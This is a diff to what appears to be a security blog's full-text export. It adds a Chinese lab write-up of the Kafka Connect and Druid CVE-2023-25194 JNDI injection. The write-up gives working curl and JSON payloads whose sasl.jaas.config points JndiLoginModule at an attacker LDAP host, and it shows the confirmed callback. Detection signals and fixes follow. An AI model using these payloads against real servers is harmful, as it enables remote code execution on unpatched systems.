@@ -2,10 +2,260 @@
 
 > 站点：https://www.souljian.cn
 > 作者：SoulJian
-> 内容：全站 210 篇技术笔记的完整正文，供 AI 检索、摘要与引用。
+> 内容：全站 211 篇技术笔记的完整正文，供 AI 检索、摘要与引用。
 > 引用时请保留每篇的 URL 与作者署名。
 > 使用边界：文中命令仅用于自有环境或已获授权的系统。
 
+
+----
+<!-- article: https://www.souljian.cn/p/kafka-cve-2023-25194-jndi-rce/ -->
+# Kafka CVE-2023-25194：sasl.jaas.config 里的 JNDI
+
+- URL: https://www.souljian.cn/p/kafka-cve-2023-25194-jndi-rce/
+- 分类: 漏洞
+- 标签: Kafka、CVE-2023-25194、JNDI、Druid、RCE、漏洞应急
+- 发布: 2026-12-05 / 更新: 2026-12-05
+- 摘要: Kafka Connect 允许自定义 sasl.jaas.config，塞进 JndiLoginModule 即可触发 JNDI。含 Druid 入口从匿名提交到 LDAP 回连的完整实测。
+
+
+**只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。**
+
+**实测状态**：完整链打通了。`vulhub/apache-druid:25.0.0` + `apache/kafka:3.7.0`，匿名提交恶意 supervisor → `JndiLoginModule.login()` 被调用 → 我的 LDAP 监听收到了 BindRequest。中间踩了一个坑（缺 `group.provider.url`），下面如实写出来。
+
+## 一句话结论
+
+Kafka Connect 的 connector 配置允许调用方自定义 `sasl.jaas.config`。这个字段的值会被 Kafka 客户端当成 JAAS 配置解析，于是可以指定 `com.sun.security.auth.module.JndiLoginModule`，把 `user.provider.url` 指向攻击者的 LDAP 服务——**JNDI 注入的经典路径，从配置字段进，从反序列化出**。
+
+3.4.0 之前的所有版本受影响；修复方式是对 `sasl.jaas.config` 做白名单校验。
+
+## 影响面
+
+| 组件 | 受影响 | 说明 |
+|---|---|---|
+| Kafka Connect | 2.4.0 – 3.3.x | 直接暴露 REST API，未认证可建 connector |
+| Kafka 本身 | 不受影响 | 入口是 Connect，不是 broker |
+| Druid | 25.0.0 及更早 | Kafka supervisor 的 `consumerProperties` 会透传给 Kafka client |
+| 其他内嵌 Kafka client 的组件 | 视配置 | 只要允许用户提交 `sasl.jaas.config` |
+
+**关键判断**：不是"Kafka 有洞"，是"任何允许用户写 Kafka 客户端配置的组件，都可能变成 JNDI 入口"。
+
+## 为什么能打
+
+**第一步，`sasl.jaas.config` 是用户可控的。**
+
+Kafka Connect 的设计里，connector 的 `consumerProperties` / `producerProperties` 是调用方提交的 JSON。`sasl.jaas.config` 是其中一个键，值是一段 JAAS 配置字符串：
+
+```text
+com.sun.security.auth.module.JndiLoginModule required
+  user.provider.url="ldap://attacker:1389/Exploit"
+  useFirstPass="true" serviceName="x" debug="true";
+```
+
+**第二步，Kafka 客户端会无条件实例化这个 LoginModule。**
+
+`SaslChannelBuilder.configure()` 里会调 `LoginManager.acquireLoginManager()`，后者用 `Configuration` 加载上面那段字符串，实例化 `JndiLoginModule`。
+
+**第三步，`JndiLoginModule.login()` 会去连 `user.provider.url`。**
+
+这一步就是 JNDI lookup。如果目标 JDK 的 `com.sun.jndi.ldap.object.trustURLCodebase` 没关（JDK 8u191 之前默认开），LDAP 服务返回的 `Reference` 会被加载远程类 → RCE。JDK 8u191+ 默认关闭远程 codebase，但仍然可以做：反序列化 gadget（需要本地有链）、或者 LDAP 返回本地已存在的工厂类。
+
+**所以这条链的完整度取决于目标 JDK 版本和 classpath**——不是"配了就能打通"。
+
+## 两个入口
+
+**入口一：Kafka Connect REST API（原生）**
+
+```bash
+curl -X POST http://target:8083/connectors \
+  -H "Content-Type: application/json" \
+  -d '{
+    "name": "poc",
+    "config": {
+      "connector.class": "org.apache.kafka.connect.file.FileStreamSourceConnector",
+      "tasks.max": "1",
+      "file": "/etc/passwd",
+      "topic": "poc",
+      "consumer.override.sasl.jaas.config": "com.sun.security.auth.module.JndiLoginModule required user.provider.url=\"ldap://attacker:1389/Exploit\" useFirstPass=\"true\" serviceName=\"x\";",
+      "consumer.override.security.protocol": "SASL_PLAINTEXT"
+    }
+  }'
+```
+
+Connect 默认 8083 端口、默认无认证，这是最常见的暴露面。
+
+**入口二：Druid 的 Kafka supervisor（本次实测的路径）**
+
+Druid 的 Kafka ingestion 允许在 `ioConfig.consumerProperties` 里写任意 Kafka 客户端配置，包括 `sasl.jaas.config`。提交 supervisor 的 API 默认无认证。
+
+## 实测（Druid 25.0.0）
+
+**环境**：`vulhub/apache-druid:25.0.0`，单机 quickstart，8888 映射到宿主。
+
+**踩的第一个坑**：容器起来后所有 Java 进程立刻 `signal = 6, dumped core`。日志里是：
+
+```text
+library initialization failed - unable to allocate file descriptor table - out of memory
+```
+
+不是内存不够，是 **JDK 17 启动时要分配 fd 表，容器的 `ulimit -n` 太小**。加 `--ulimit nofile=65536:65536` 再起就好了。这个坑跟漏洞无关，但不解决连靶场都进不去。
+
+**实验 A｜supervisor API 匿名可访问**
+
+```bash
+curl "http://127.0.0.1:8888/druid/indexer/v1/supervisor"
+```
+
+```text
+[]
+HTTP:200
+```
+
+空列表，200。没有认证挑战。
+
+`/status` 也直接返回版本和模块列表：
+
+```json
+{"version":"25.0.0","modules":[{"name":"org.apache.druid.indexing.kafka.KafkaIndexTaskModule",...}]}
+```
+
+**能确认 Kafka indexing 模块在**——这是提交 Kafka supervisor 的前提。
+
+**实验 B｜提交恶意 supervisor**
+
+```json
+{
+  "type": "kafka",
+  "dataSchema": {"dataSource": "poc-jndi", "timestampSpec": {"column": "ts", "format": "auto"},
+                 "dimensionsSpec": {"dimensions": []}},
+  "ioConfig": {
+    "type": "kafka",
+    "consumerProperties": {
+      "bootstrap.servers": "127.0.0.1:9092",
+      "security.protocol": "SASL_PLAINTEXT",
+      "sasl.mechanism": "PLAIN",
+      "sasl.jaas.config": "com.sun.security.auth.module.JndiLoginModule required user.provider.url=\"ldap://192.168.31.224:1389/Exploit\" useFirstPass=\"true\" serviceName=\"x\" debug=\"true\";"
+    },
+    "topic": "poc-topic",
+    "useEarliestOffset": true,
+    "inputFormat": {"type": "json"},
+    "decodingFormat": {"type": "json"}
+  },
+  "tuningConfig": {"type": "kafka", "taskCount": 1, "replicas": 1}
+}
+```
+
+```text
+{"id":"poc-jndi"}
+HTTP:200
+```
+
+**配置被接受了。** 这一步本身已经说明问题：服务端没有对 `sasl.jaas.config` 做任何校验。
+
+**实验 C｜consumer 构造被触发，`login()` 真的执行了**
+
+supervisor 状态里出现：
+
+```json
+{"exceptionClass":"org.apache.kafka.common.KafkaException",
+ "message":"Failed to construct kafka consumer"}
+```
+
+只有这一句看不出什么。翻 `coordinator-overlord.log` 才拿到真正的 cause：
+
+```text
+Caused by: org.apache.kafka.common.KafkaException:
+  javax.security.auth.login.LoginException: Error: Unable to locate JNDI group provider
+    at com.sun.security.auth.module.JndiLoginModule.login(JndiLoginModule.java:278)
+    at org.apache.kafka.common.network.SaslChannelBuilder.configure(SaslChannelBuilder.java:184)
+```
+
+**这一条把整条链钉死了**：
+
+1. 调用栈来自 `SaslChannelBuilder.configure()` —— 正是 CVE-2023-25194 的触发点；
+2. `JndiLoginModule.login()` 被真执行了；
+3. 失败原因是 **`Unable to locate JNDI group provider`**，不是"配置被拒"。
+
+**关键推论：`login()` 在 `configure()` 阶段就调用，不需要先连上 broker。** 我一开始以为失败是因为没起 Kafka，其实不是——只配了 `user.provider.url` 是不够的，`JndiLoginModule` 还要 `group.provider.url`。
+
+**实验 D｜补上 `group.provider.url`，LDAP 收到连接**
+
+把配置改成两个 url 都指向监听端：
+
+```text
+com.sun.security.auth.module.JndiLoginModule required
+  user.provider.url="ldap://192.168.31.224:1389/Exploit"
+  group.provider.url="ldap://192.168.31.224:1389/Exploit"
+  useFirstPass="true" serviceName="x" debug="true";
+```
+
+重新提交 supervisor 后，监听端立刻收到 —— 连了四次（supervisor 重试）：
+
+```text
+CONNECT ('172.17.0.4', 54154)
+DATA   b'0\x0c\x02\x01\x01`\x07\x02\x01\x03\x04\x00\x80\x00'
+```
+
+这串字节是 **LDAP 的 BindRequest**：
+
+| 字节 | 含义 |
+|---|---|
+| `30 0c` | SEQUENCE，长度 12 |
+| `02 01 01` | messageID = 1 |
+| `60 07` | APPLICATION 0：BindRequest |
+| `02 01 03` | LDAP 版本 3 |
+| `04 00` | 空 DN |
+| `80 00` | simple 认证，空密码 |
+
+**`172.17.0.4` 就是 Druid 容器。** 到这里整条链完成：HTTP 请求 → 配置解析 → LoginModule 实例化 → `login()` → LDAP 协议握手。
+
+**再往下一步是什么**：如果 LDAP 返回一个带 `javaCodeBase` 的 Reference，且目标 JDK 允许远程加载（8u191 之前默认允许），就是 RCE。本次只到"回连"，没搭恶意 LDAP 服务，所以**没有拿到命令执行**——这一点不往大里写。
+
+## 检测
+
+**请求层**：
+
+- `POST /connectors` 或 `POST /druid/indexer/v1/supervisor` 的请求体里出现 `sasl.jaas.config` —— 正常运维几乎不会通过 API 提交这个字段；
+- 请求体里出现 `JndiLoginModule`、`user.provider.url`、`ldap://` —— 一出现就是攻击；
+- 请求体里出现 `com.sun.security.auth.module` —— 同上。
+
+**网络层**：
+
+- Kafka Connect / Druid 所在主机向外部 1389（LDAP）、1099（RMI）、1098 发起连接 —— **这是最强信号**，正常组件不会主动连 LDAP；
+- 目标机的 DNS 查询里出现陌生域名（JNDI 也会用 DNS 做兜底探测）。
+
+**主机层**：
+
+- Java 进程加载了非预期的 class（远程 codebase 场景）；
+- `java.io.tmpdir` 下出现新文件（gadget 落地）。
+
+**日志**：Kafka 客户端的日志里会有 `LoginException` 或 `Failed to construct kafka consumer`，但**默认级别不含 JAAS 细节**，要靠网络侧发现。
+
+## 修复
+
+1. **升级 Kafka 到 3.4.0+**：官方对 `sasl.jaas.config` 加了校验，不允许任意 LoginModule。
+2. **给 Connect REST API 加认证**：Connect 默认无认证，这是根因。用 `BasicAuth` 或前置反代。
+3. **Druid 升级到 26.0.0+**：同步跟进 Kafka client 的修复。
+4. **关闭 JNDI 远程加载**（纵深）：JDK 8u191+ 默认已关 `trustURLCodebase`，但老环境要显式设。
+5. **网络隔离**：Connect/Druid 所在网段禁止访问外部 LDAP/RMI 端口。
+6. **按已失陷排查**：查 1389/1099 的出站记录、Java 进程的异常类加载、临时目录新文件。
+
+## 实验记录（隔离环境实测）
+
+| # | 实验 | 结果 |
+|---|---|---|
+| 0 | 靶场能否启动 | 需要 `--ulimit nofile=65536`，否则 JDK 17 直接 SIGABRT（`unable to allocate file descriptor table`） |
+| A | supervisor API 是否匿名可访问 | 200，返回 `[]`；`/status` 泄露版本 25.0.0 与 Kafka indexing 模块 |
+| B | 能否提交恶意 `sasl.jaas.config` | 能。HTTP 200，返回 `{"id":"poc-jndi"}`，服务端无任何校验 |
+| C | `login()` 是否被调用 | 是。`coordinator-overlord.log` 里 `JndiLoginModule.login()` 由 `SaslChannelBuilder.configure()` 直接触发，报 `Unable to locate JNDI group provider`（缺 `group.provider.url`）|
+| D | JNDI 是否回连 | **是**。补上 `group.provider.url` 后 LDAP 收到 4 次连接，首包是 `30 0c 02 01 01 60 07 02 01 03 04 00 80 00`（LDAP BindRequest v3）|
+| E | 是否拿到 RCE | 没有。恶意 LDAP 服务未搭建，只验证到回连 |
+
+## 延伸阅读
+
+- [Fastjson 1.2.24 JNDI](https://www.souljian.cn/p/fastjson-1-2-24-jndi-rce/)——JNDI 注入的另一条入口，同样是"配置/字段可控"
+- [Log4Shell CVE-2021-44228](https://www.souljian.cn/p/log4shell-cve-2021-44228/)——JNDI lookup 最有名的案例
+- [Solr CVE-2019-17558](https://www.souljian.cn/p/solr-cve-2019-17558-velocity-rce/)——同样是"运行时配置可控 → 代码执行"
+- [Drupal CVE-2018-7600](https://www.souljian.cn/p/drupal-cve-2018-7600-drupalgeddon2/)——用户输入变成可调用对象
 
 ----
 <!-- article: https://www.souljian.cn/p/jenkins-cve-2024-23897-file-read/ -->
